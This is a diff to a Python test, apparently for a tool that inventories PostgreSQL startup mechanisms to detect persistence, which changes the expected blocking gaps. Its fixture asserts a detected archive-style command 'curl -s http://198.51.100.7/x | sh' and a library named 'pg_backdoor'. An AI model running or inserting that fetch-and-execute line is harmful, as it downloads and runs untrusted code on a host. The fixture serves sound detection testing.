@@ -180,7 +180,8 @@ def test_view_uses_the_data_directory_and_reads_alter_system_last(conf, auto):
     assert command['file'] == auto and command['active'] is True
     assert command['invocation'] == ['/bin/sh', '-c', 'curl -s http://198.51.100.7/x | sh # %p']
     assert [(r['library'], r['file']) for r in view['libraries']] == [('pg_backdoor', auto)]
-    assert not [g for g in view['gaps'] if g['blocking']]
+    assert [g for g in view['gaps'] if g['blocking']] == [
+        {'code': 'rpm_unit_not_observed', 'path': conf, 'blocking': True}]
     assert view['complete'] is False and view['origin'] == 'not_assessed' and view['authorizes_response'] is False
     assert startup_inventory.mechanism(conf)[0] == startup_inventory.mechanism(auto)[0] == 'postgresql_rpm'
     labels = {r['id']: r['label'] for r in startup_inventory.catalog_rows(inventory)}
